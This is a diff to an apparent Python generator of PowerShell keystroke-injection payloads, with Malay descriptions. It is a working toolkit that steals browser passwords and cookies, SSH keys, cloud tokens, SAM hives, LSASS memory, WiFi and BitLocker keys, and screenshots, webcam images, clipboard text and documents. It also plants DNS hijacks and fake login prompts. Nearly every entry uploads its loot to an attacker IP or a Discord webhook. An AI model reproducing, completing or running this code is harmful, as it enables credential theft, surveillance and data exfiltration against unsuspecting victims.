@@ -29,12 +29,12 @@ DLY = "DEFAULTDELAY 20\n"
 # SINK=discord -> webhook Discord (multipart files[0])
 UD = (
     "$sg=@{s='" + SINK + "';w='" + WH + "';u='http://" + IP + ":" + PORT + "/up'};"
-    "function UD($f){if(!(Test-Path $f)){return};"
+    "function UD($f,$nm){if(!(Test-Path $f)){return};"
     "if($sg.s -eq 'discord'){"
     "$b='----bd'+[guid]::NewGuid().ToString('N');"
     "$e=[Text.Encoding]::GetEncoding('iso-8859-1');"
-    "$n=[IO.Path]::GetFileName($f);$y=[IO.File]::ReadAllBytes($f);"
-    "$h=\"--$b`r`nContent-Disposition: form-data; name=`\"files[0]`\"; filename=`\"$n`\"`r`nContent-Type: application/octet-stream`r`n`r`n\";"
+    "if(!$nm){$nm=[IO.Path]::GetFileName($f)};$nm=$nm+[guid]::NewGuid().ToString().Substring(0,4)+[IO.Path]::GetExtension($f);$y=[IO.File]::ReadAllBytes($f);"
+    "$h=\"--$b`r`nContent-Disposition: form-data; name=`\"files[0]`\"; filename=`\"$nm`\"`r`nContent-Type: application/octet-stream`r`n`r`n\";"
     "$t=\"`r`n--$b--`r`n\";$w=New-Object Net.WebClient;"
     "$w.Headers.Add('Content-Type',\"multipart/form-data; boundary=$b\");"
     "try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catch{}}"
@@ -115,18 +115,18 @@ add(C, "sysinfo", "Profile host (OS, CPU, RAM, disk, user, AV)", ps(
     "Get-PSDrive C|%{'DISK FREE '+[math]::Round($_.Free/1GB,1)+'GB'};"
     "Get-CimInstance -Namespace root/SecurityCenter2 -Class AntiVirusProduct|%{$_.displayName};"
     "ipconfig|Select-String 'IPv4'|Out-File $o -Encoding utf8;"
-    "UD $o"))
+    "UD ($o,'sysinfo')"))
 
 add(C, "installed_apps", "Senarai aplikasi terpasang (cari software bernilai)", ps(
     UD+"$o=$env:TEMP+'\\ap.txt';"
     "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall /s /v DisplayName 2>$null|"
     "Select-String 'DisplayName'|%{($_.Line -split 'REG_SZ')[1]}|Out-File $o -Encoding utf8;"
-    "UD $o"))
+    "UD ($o,'installed-apps')"))
 
 add(C, "network_map", "ARP, route, DNS, port listen, share", ps(
     UD+"$o=$env:TEMP+'\\n.txt';arp -a;route print;ipconfig /all;netstat -ano|Select-String LISTENING;"
     "net share|Out-File $o -Encoding utf8;"
-    "UD $o"))
+    "UD ($o,'network-map')"))
 
 add(C, "local_admins", "Senarai admin tempatan + kumpulan RDP",
     cmdp("net localgroup administrators & net localgroup \"Remote Desktop Users\""))
@@ -134,41 +134,41 @@ add(C, "local_admins", "Senarai admin tempatan + kumpulan RDP",
 add(C, "domain_trust_recon", "Domain, DC, trust, GPO (admin)", psadmin(
     UD+"$o=$env:TEMP+'\\d.txt';'DOMAIN: '+$env:USERDOMAIN;nltest /dsgetdc:$env:USERDOMAIN;nltest /trusted_domains;"
     "nltest /domain_trusts /all_trusts;gpresult /r /scope:computer 2>$null|Out-File $o -Encoding utf8;"
-    "UD $o"))
+    "UD ($o,'domain-trust-recon')"))
 
 add(C, "usb_history", "Rekod USB dipasang (cari backup & kunci)", ps(
     UD+"$o=$env:TEMP+'\\u.txt';$k='HKLM:\\SYSTEM\\CurrentControlSet\\Enum\\USBSTOR\\*';"
     "Get-ItemProperty $k -EA 0|%{$_.FriendlyName+' | '+$_.Mfg}|Out-File $o -Encoding utf8;"
-    "UD $o"))
+    "UD ($o,'usb-history')"))
 
 add(C, "recent_files", "50 fail terkini dibuka (petunjuk kerja user)", ps(
     UD+"$o=$env:TEMP+'\\r.txt';Get-ChildItem $env:APPDATA\\Microsoft\\Windows\\Recent -EA 0|"
     "Sort LastWriteTime -Desc|Select -First 50 FullName,LastWriteTime|Out-File $o -Encoding utf8;"
-    "UD $o"))
+    "UD ($o,'recent-files')"))
 
 add(C, "processes_services", "Proses berjalan + perkhidmatan auto-start", ps(
     UD+"$o=$env:TEMP+'\\p.txt';Get-Process|Sort CPU -Desc|Select -First 40 "
     "Name,Id,WS,Path|Out-File $o -Encoding utf8;Get-Service|Where StartType -eq 'Automatic'|"
     "Select Name,Status,DisplayName|Out-File $o -Append -Encoding utf8;"
-    "UD $o"))
+    "UD ($o,'processes-services')"))
 
 add(C, "env_dump", "Variable persekitaran penuh (path, token, SDK)", ps(
     UD+"Get-ChildItem Env:|Format-List|Out-File $env:TEMP\\e.txt -Encoding utf8;"
-    "UD ($env:TEMP+'\\e.txt')"))
+    "UD ($env:TEMP+'\\e.txt','env-dump')"))
 
 # =============================================================== 02 CREDENTIAL
 # =============================================================== 02 CREDENTIAL
 C = "02_Credential"
 add(C, "cmdkey_dump", "Simpan kredensial Credential Manager sahaja", ps(
     UD+"cmdkey /list|Out-File $env:TEMP\\c.txt -Encoding utf8;"
-    "UD ($env:TEMP+'\\c.txt')"))
+    "UD ($env:TEMP+'\\c.txt','cmdkey-credentials')"))
 
 add(C, "wifi_profiles", "Semua profil WiFi + kunci plaintext", ps(
     UD+"$o=$env:TEMP+'\\w';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
     "netsh wlan export profile key=clear folder=$o|Out-Null;"
     "$z=$env:TEMP+'\\w.zip';"
     "Compress-Archive -Path ($o+'\\*') -DestinationPath $z -Force;"
-    "UD ($z)"))
+    "UD ($z,'wifi-profiles')"))
 
 add(C, "browser_passwords", "Chrome/Edge/Brave/Firefox: Login Data + Local State + logins.json + key4.db",
     ps(
@@ -182,7 +182,7 @@ add(C, "browser_passwords", "Chrome/Edge/Brave/Firefox: Login Data + Local State
     "Get-ChildItem $p -Recurse -Depth 3 -Include logins.json,key4.db,cookies.sqlite -EA 0|"
     "Select -First 20|%{try{Copy-Item $_.FullName ($o+'\\ff_'+$_.Name) -Force -EA 0}catch{}}}}"
     "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\b.zip') -Force;"
-    "UD ($env:TEMP+'\\b.zip')",
+    "UD ($env:TEMP+'\\b.zip','browser-logins')",
     ), "Chrome 127+ v20 blob perlu DPAPI App-Bound; fail tetap berguna untuk tool offline.")
 
 add(C, "saved_sessions_tokens", "Cookie + Local Storage (sesi web tanpa password)", ps(
@@ -193,14 +193,14 @@ add(C, "saved_sessions_tokens", "Cookie + Local Storage (sesi web tanpa password
     "Get-ChildItem (Join-Path $_.FullName $f) -EA 0|Select -First 5|"
     "%{try{Copy-Item $_.FullName ($o+'\\'+$_.BaseName+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA 0}catch{}}}}}"
     "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\s.zip') -Force;"
-    "UD ($env:TEMP+'\\s.zip')"))
+    "UD ($env:TEMP+'\\s.zip','browser-sessions')"))
 
 add(C, "ssh_gpg_keys", "Kunci SSH, known_hosts, gpg, config", ps(
     UD+"$o=$env:TEMP+'\\k';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
     "foreach($i in @(\"$env:USERPROFILE\\.ssh\",\"$env:APPDATA\\gnupg\",\"$env:USERPROFILE\\.gitconfig\")){"
     "if(Test-Path $i){Copy-Item $i ($o+'\\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};"
     "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\k.zip') -Force;"
-    "UD ($env:TEMP+'\\k.zip')"))
+    "UD ($env:TEMP+'\\k.zip','ssh-keys')"))
 
 add(C, "cloud_cli_tokens", "Token AWS / Azure / GCP / gh / npm / docker", ps(
     UD+"$o=$env:TEMP+'\\t';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
@@ -209,21 +209,21 @@ add(C, "cloud_cli_tokens", "Token AWS / Azure / GCP / gh / npm / docker", ps(
     "\"$env:USERPROFILE\\.kube\",\"$env:APPDATA\\NuGet\\NuGet.Config\",\"$env:USERPROFILE\\.netrc\")){"
     "if(Test-Path $i){Copy-Item $i ($o+'\\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};"
     "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\t.zip') -Force;"
-    "UD ($env:TEMP+'\\t.zip')"))
+    "UD ($env:TEMP+'\\t.zip','cloud-tokens')"))
 
 add(C, "vault_credentials", "Fail kredensial: .git-credentials, sftp.json, id_rsa, *.kdbx", ps(
     UD+"$o=$env:TEMP+'\\v';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
     "Get-ChildItem $env:USERPROFILE -Recurse -Depth 4 -Force -Include .git-credentials,sftp.json,*.kdbx,*.ppk -EA 0|"
     "Select -First 30|%{try{Copy-Item $_.FullName ($o+'\\'+$_.Name+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA 0}catch{}};"
     "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\v.zip') -Force;"
-    "UD ($env:TEMP+'\\v.zip')"))
+    "UD ($env:TEMP+'\\v.zip','windows-vault')"))
 
 add(C, "rdp_autologon", "Sejarah RDP, autologon, kredensial tersimpan (admin)", psadmin(
     UD+"$o=$env:TEMP+'\\rd.txt';Get-ChildItem 'HKCU:\\Software\\Microsoft\\Terminal Server Client\\Default' -EA 0"
     "|%{Get-ItemProperty $_.PSPath}|Select *|Out-File $o -Encoding utf8;"
     "Get-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon'"
     "|Select DefaultUserName,AutoAdminLogon,DefaultDomainName|Out-File $o -Append -Encoding utf8;"
-    "UD $o"))
+    "UD ($o,'rdp-autologon')"))
 
 add(C, "vpn_phonebook", "Profil VPN + PBK (pulih guna rasdial)", ps(
     UD+"$o=$env:TEMP+'\\vpn';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
@@ -231,11 +231,11 @@ add(C, "vpn_phonebook", "Profil VPN + PBK (pulih guna rasdial)", ps(
     "Get-ChildItem \"$env:PROGRAMDATA\\Microsoft\\Network\\Connections\\Pbk\" -EA 0|"
     "Copy-Item -Destination $o -Force -EA 0 2>$null;"
     "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\vpn.zip') -Force;"
-    "UD ($env:TEMP+'\\vpn.zip')"))
+    "UD ($env:TEMP+'\\vpn.zip','vpn-phonebook')"))
 
 add(C, "bitlocker_keys", "Kunci pemulihan BitLocker + status (admin)", psadmin(
     UD+"manage-bde -status;manage-bde -protectors -get C: 2>$null|Out-File $env:TEMP\\bl.txt -Encoding utf8;"
-    "UD ($env:TEMP+'\\bl.txt')"))
+    "UD ($env:TEMP+'\\bl.txt','bitlocker-keys')"))
 
 add(C, "ntlm_hash_dump", "Dump hash SAM/SECURITY/CACHE (perlu admin, offline crack)",
     psadmin(
@@ -243,7 +243,7 @@ add(C, "ntlm_hash_dump", "Dump hash SAM/SECURITY/CACHE (perlu admin, offline cra
     "reg save HKLM\\SAM ($o+'\\SAM') /y|Out-Null;reg save HKLM\\SYSTEM ($o+'\\SYSTEM') /y|Out-Null;"
     "reg save HKLM\\SECURITY ($o+'\\SECURITY') /y|Out-Null;"
     "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\h.zip') -Force;"
-    "UD ($env:TEMP+'\\h.zip')"))
+    "UD ($env:TEMP+'\\h.zip','ntlm-hashes')"))
 
 add(C, "dpapi_masterkeys", "Master key DPAPI user (nyahsulit fail .pfx/.rdp)", ps(
     UD+"$o=$env:TEMP+'\\d';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
@@ -255,7 +255,7 @@ add(C, "dpapi_masterkeys", "Master key DPAPI user (nyahsulit fail .pfx/.rdp)", p
     "if(@(Get-ChildItem $o -File -EA 0).Count -gt 0){"
     "Compress-Archive -Path ($o+'\\*') -DestinationPath $z -Force}else{"
     "Get-ChildItem $s -Recurse -EA 0|%{$_.FullName}|Out-File ($z+'.txt')};"
-    "if(Test-Path $z){UD ($z)}else{UD ($z+'.txt')}"))
+    "if(Test-Path $z){UD ($z,'dpapi-masterkeys')}else{UD ($z+'.txt','dpapi-masterkeys')}"))
 
 add(C, "ntlm_hash_dump", "Dump hash SAM/SECURITY/CACHE (perlu admin, offline crack)",
     psadmin(
@@ -263,7 +263,7 @@ add(C, "ntlm_hash_dump", "Dump hash SAM/SECURITY/CACHE (perlu admin, offline cra
     "reg save HKLM\\SAM ($o+'\\SAM') /y|Out-Null;reg save HKLM\\SYSTEM ($o+'\\SYSTEM') /y|Out-Null;"
     "reg save HKLM\\SECURITY ($o+'\\SECURITY') /y|Out-Null;"
     "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\h.zip') -Force;"
-    "UD ($env:TEMP+'\\h.zip')"))
+    "UD ($env:TEMP+'\\h.zip','ntlm-hashes')"))
 
 add(C, "ntlm_hash_dump", "Dump hash SAM/SECURITY/CACHE (perlu admin, offline crack)",
     psadmin(
@@ -271,7 +271,7 @@ add(C, "ntlm_hash_dump", "Dump hash SAM/SECURITY/CACHE (perlu admin, offline cra
     "reg save HKLM\\SAM ($o+'\\SAM') /y|Out-Null;reg save HKLM\\SYSTEM ($o+'\\SYSTEM') /y|Out-Null;"
     "reg save HKLM\\SECURITY ($o+'\\SECURITY') /y|Out-Null;"
     "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\h.zip') -Force;"
-    "UD ($env:TEMP+'\\h.zip')"))
+    "UD ($env:TEMP+'\\h.zip','ntlm-hashes')"))
 
 # =============================================================== 03 EXFIL
 C = "03_Exfil"
@@ -290,66 +290,66 @@ add(C, "desktop_snapshot", "Desktop + Documents + Downloads (recursive, cap 100M
     "\"$env:USERPROFILE\\Downloads\")|Where {Test-Path $_};"
     "Get-ChildItem $src -Recurse -Depth 3 -Force -EA 0|Where {$_.Length -lt 20MB -and $_.Name -notlike '~$*'}|"
     "Select -First 500|Compress-Archive -Dest $z -Force;"
-    "if(Test-Path $z){UD ($z)}"))
+    "if(Test-Path $z){UD ($z,'desktop-snapshot')}"))
 
 add(C, "screenshot", "Screenshot skrin penuh sekarang", ps(
     AJ+UD+";$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;$bmp=New-Object Drawing.Bitmap $b.Width,$b.Height;"
     "$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen($b.Location,[Drawing.Point]::Empty,$b.Size);"
     "$f=$env:TEMP+'\\sc.png';$bmp.Save($f);"
-    "UD $f"))
+    "UD ($f,'screenshot')"))
 
 add(C, "screenshot_loop", "10 screenshot setiap 5 saat", ps(
     AJ+UD+";for($i=1;$i -le 10;$i++){$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;"
     "$bmp=New-Object Drawing.Bitmap $b.Width,$b.Height;"
     "$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen($b.Location,[Drawing.Point]::Empty,$b.Size);"
     "$f=$env:TEMP+'\\s'+$i+'.png';$bmp.Save($f);"
-    "UD $f;"
+    "UD ($f,'screenshot-loop');"
     "$bmp.Dispose();$g.Dispose();Start-Sleep 5}"))
 
 add(C, "code_repos", "Projek dalaman: git repo, node_modules skip, .env", ps(
     UD+"$z=$env:TEMP+'\\cd.zip';Get-ChildItem $env:USERPROFILE -Recurse -Depth 3 -Force -EA 0 "
     "|Where {$_.Name -in @('.env','package.json','docker-compose.yml') -and $_.Length -lt 1MB}|"
     "Select -First 200|Compress-Archive -Dest $z -Force;"
-    "if(Test-Path $z){UD ($z)}"))
+    "if(Test-Path $z){UD ($z,'code-repos')}"))
 
 add(C, "minus_desktop_mirror", "Salinan penuh Desktop (semua fail, tanpa tapisan)", ps(
     UD+"$z=$env:TEMP+'\\dsk.zip';Get-ChildItem \"$env:USERPROFILE\\Desktop\" -Recurse -Force -EA 0|"
     "Where Length -lt 30MB|Compress-Archive -Dest $z -Force;"
-    "if(Test-Path $z){UD ($z)}"))
+    "if(Test-Path $z){UD ($z,'desktop-mirror')}"))
 
 add(C, "excel_financial", "Buku kerja Excel/CSV sahaja (audit kewangan)", ps(
     UD+"$z=$env:TEMP+'\\x.zip';Get-ChildItem $env:USERPROFILE -Recurse -Depth 4 -Force -Include *.xls*,*.csv -EA 0|"
     "Where {$_.Length -lt 10MB -and $_.Name -notlike '~$*'}|Select -First 300|Compress-Archive -Dest $z -Force;"
-    "if(Test-Path $z){UD ($z)}"))
+    "if(Test-Path $z){UD ($z,'excel-financial')}"))
 
 add(C, "email_export", "Dump profil Outlook + OST/PST path (admin)", ps(
     UD+"$o=$env:TEMP+'\\em.txt';Get-ChildItem \"$env:LOCALAPPDATA\\Microsoft\\Outlook\" -EA 0|"
     "Select Name,Length,LastWriteTime|Out-File $o -Encoding utf8;"
     "Get-ItemProperty 'HKCU:\\Software\\Microsoft\\Office\\*\\Outlook\\Profiles\\*' -EA 0|"
     "Select *|Out-File $o -Append -Encoding utf8;"
-    "UD $o"))
+    "UD ($o,'outlook-export')"))
 
 add(C, "outlook_pst_copy", "Salin fail .ost/.pst (mail penuh)", ps(
     UD+"Get-ChildItem \"$env:LOCALAPPDATA\\Microsoft\\Outlook\" -Filter *.ost -EA 0|"
     "Where Length -lt 300MB|Select -First 1|ForEach{"
-    "UD ($_.FullName)}"))
+    "UD ($_.FullName,'outlook-pst')}"))
 
 add(C, "onedrive_datamirror", "Manifest OneDrive + senarai semua fail awan", ps(
     UD+"Get-ChildItem $env:USERPROFILE -Directory -Force|Where Name -match 'OneDrive|Dropbox|Google Drive'|"
     "Get-ChildItem -Recurse -Depth 3 -EA 0|Select FullName,Length,LastWriteTime|"
     "Out-File $env:TEMP\\od.txt -Encoding utf8;"
-    "UD ($env:TEMP+'\\od.txt')"))
+    "UD ($env:TEMP+'\\od.txt','onedrive-mirror')"))
 
 add(C, "discord_webhook_exfil", "Dokumen -> webhook Discord (sifar server)", ps(
     UD+"$z=$env:TEMP+'\\dc.zip';"
     "Get-ChildItem $env:USERPROFILE+'\\Documents' -Recurse -Depth 2 -EA 0|"
     "Where {$_.Length -lt 5MB -and $_.Name -notlike '~$*'}|Select -First 40|"
     "Compress-Archive -DestinationPath $z -Force;"
-    "UD ($z)"))
+    "UD ($z,'documents-discord')"))
 
 add(C, "single_file", "Exfil satu fail tertentu (tukar path)", ps(
     UD+"$f=$env:USERPROFILE+'\\Desktop\\_payload_target.docx';"
-    "UD $f"))
+    "UD ($f,'target-file')"))
 
 # =============================================================== 04 EXEC
 C = "04_Execution"
@@ -535,7 +535,7 @@ add(C, "wireguard_copy", "Salin konfigurasi WireGuard/OpenVPN",
        "foreach($i in @(\"$env:PROGRAMDATA\\WireGuard\",\"$env:APPDATA\\OpenVPN\",\"$env:PROGRAMFILES\\OpenVPN\\config\")) "
        "{if(Test-Path $i){Copy-Item $i $o -Recurse -Force -EA 0}};"
        "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\wg.zip') -Force;"
-       "UD ($env:TEMP+'\\wg.zip')"))
+       "UD ($env:TEMP+'\\wg.zip','wireguard-copy')"))
 
 add(C, "dns_hijack", "Tukar DNS ke penyerang (admin)",
     cmdp("netsh interface ip set dns \"Ethernet\" static "+IP+" & netsh interface ip add dns \"Ethernet\" 8.8.8.8 index=2",
@@ -642,7 +642,7 @@ add(C, "lsass_minidump_ps", "MiniDump LSASS PowerShell (admin)",
     psadmin(UD+"$k=Add-Type -MemberDefinition '[DllImport(\"dbghelp.dll\")]public static extern bool MiniDumpWriteDump(IntPtr h,uint i,IntPtr f,int t,IntPtr a,IntPtr u,IntPtr c);' "
             "-Name D -PassThru;$p=Get-Process lsass;$f=[IO.File]::Create($env:TEMP+'\\l.dmp');"
             "$k::MiniDumpWriteDump($p.Handle,$p.Id,$f.SafeFileHandle.DangerousGetHandle(),2,[IntPtr]::Zero,[IntPtr]::Zero,[IntPtr]::Zero)|Out-Null;"
-            "$f.Close();UD ($env:TEMP+'\\l.dmp')"))
+            "$f.Close();UD ($env:TEMP+'\\l.dmp','lsass-minidump-ps')"))
 
 # =============================================================== 08 SPREAD
 C = "08_Lateral"
@@ -675,7 +675,7 @@ add(C, "mapped_drives_enum", "Senarai drive terpeta + share boleh tulis",
 add(C, "onedrive_share_enum", "Muat turun folder Kongsi dengan saya (OneDrive)",
     ps(UD+"$p=\"$env:USERPROFILE\\OneDrive - *\\Shared\";Get-ChildItem $p -Recurse -Depth 2 -EA 0|"
        "Select -First 100 FullName|Out-File $env:TEMP\\sh.txt -Encoding utf8;"
-       "UD ($env:TEMP+'\\sh.txt')"))
+       "UD ($env:TEMP+'\\sh.txt','onedrive-share-enum')"))
 
 add(C, "printnightmare_probe", "Semak print spooler + driver (PrintNightmare)",
     ps("Get-Service Spooler|Select Status,StartType;Get-PrinterDriver|Select Name;"
@@ -762,7 +762,7 @@ add(C, "fake_login_box", "Kotak kredensial palsu (mesra korban)",
        "$p=New-Object Windows.Forms.TextBox;$p.UseSystemPasswordChar=$true;$p.SetBounds(20,45,320,30);$f.Controls.Add($p);"
        "$b=New-Object Windows.Forms.Button;$b.Text='OK';$b.SetBounds(255,90,85,28);$f.Controls.Add($b);"
        "$b.Add_Click({$s=$env:TEMP+'\\p.txt';$p.Text|Out-File $s -Encoding utf8;"
-       "UD $s;$f.Close()});"
+       "UD ($s,'fake-login-box');$f.Close()});"
        "$f.AcceptButton=$b;[void]$f.ShowDialog()"))
 
 add(C, "fake_login_loop", "Kotak kredensial palsu berulang 3 kali",
@@ -823,7 +823,7 @@ add(C, "open_webcam_shots", "5 gambar webcam via ffmpeg (kalau ada)",
     ps(UD+"$o=$env:TEMP+'\\wc';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
        "ffmpeg -f dshow -i video=\"default\" -frames:v 5 -y ($o+'\\c%d.jpg') 2>$null;"
        "if(Test-Path ($o+'\\c1.jpg')){Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\wc.zip') -Force;"
-       "UD ($env:TEMP+'\\wc.zip')}"))
+       "UD ($env:TEMP+'\\wc.zip','open-webcam-shots')}"))
 
 # =============================================================== 11 KEYSLOG
 C = "11_Input"
@@ -881,13 +881,13 @@ add(C, "clipboard_logger", "Log clipboard berubah selama 10 minit",
        "while($n -lt 120){$c=try{[Windows.Forms.Clipboard]::GetText()}catch{$null};"
        "if($c -and $c -ne $l){$l=$c;('--- '+$c)|Out-File $o -Append -Encoding utf8};"
        "Start-Sleep 5;$n++};"
-       "if(Test-Path $o){UD $o}",
+       "if(Test-Path $o){UD ($o,'clipboard-log')}",
        ), "10 minit = 120 kitaran 5s. Tambah/mengurang ikut keperluan.")
 
 add(C, "clipboard_once", "Exfil clipboard semasa sahaja",
     ps(AJ+UD+";$c=[Windows.Forms.Clipboard]::GetText();"
        "$c|Out-File $env:TEMP\\cb.txt -Encoding utf8;"
-       "UD ($env:TEMP+'\\cb.txt')"))
+       "UD ($env:TEMP+'\\cb.txt','clipboard')"))
 
 add(C, "screenshot_on_click", "Screenshot setiap kali klik (30 tangkapan)",
     ps(AJ+UD+";$o=$env:TEMP+'\\cl';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
@@ -896,12 +896,12 @@ add(C, "screenshot_on_click", "Screenshot setiap kali klik (30 tangkapan)",
        "$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen(0,0,0,0,$b.Size);"
        "$bmp.Save($o+'\\'+$i+'.jpg');$bmp.Dispose();Start-Sleep 10};"
        "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\cl.zip') -Force;"
-       "UD ($env:TEMP+'\\cl.zip')"))
+       "UD ($env:TEMP+'\\cl.zip','screenshot-on-click')"))
 
 add(C, "active_window_list", "Senarai tetingkap aktif sekarang (konteks)",
     ps(UD+"(Get-Process|Where MainWindowTitle|Select ProcessName,MainWindowTitle|"
        "Out-File $env:TEMP\\w.txt -Encoding utf8);"
-       "UD ($env:TEMP+'\\w.txt')"))
+       "UD ($env:TEMP+'\\w.txt','active-windows')"))
 
 add(C, "form_autofill_grab", "Tangkap teks borang terbuka (UIAutomation)",
     ps(UD+"Add-Type -AssemblyName UIAutomationClient;"
@@ -912,7 +912,7 @@ add(C, "form_autofill_grab", "Tangkap teks borang terbuka (UIAutomation)",
        "$r.FindAll([System.Windows.Automation.TreeScope]::Descendants,$c)|"
        "%{$_.GetCurrentPattern([System.Windows.Automation.ValuePattern]::Pattern).Current.Value}|"
        "Out-File $env:TEMP\\f.txt -Encoding utf8;"
-       "UD ($env:TEMP+'\\f.txt')"))
+       "UD ($env:TEMP+'\\f.txt','form-values')"))
 
 # =============================================================== 12 BONUS
 C = "12_Bonus"
@@ -969,7 +969,7 @@ add(C, "upload_manifests_only", "Exfil manifest projek (tak muat turun besar)",
        "build.gradle,requirements.txt,*.csproj -EA 0|Select -First 40|"
        "%{'### '+$_.FullName;Get-Content $_.FullName -TotalCount 20}|"
        "Out-File $env:TEMP\\mn.txt -Encoding utf8;"
-       "UD ($env:TEMP+'\\mn.txt')"))
+       "UD ($env:TEMP+'\\mn.txt','upload-manifests-only')"))
 
 # ---------------------------------------------- varian hantar ke Discord
 for _c, _n, _d, _b, _nt in list(P):
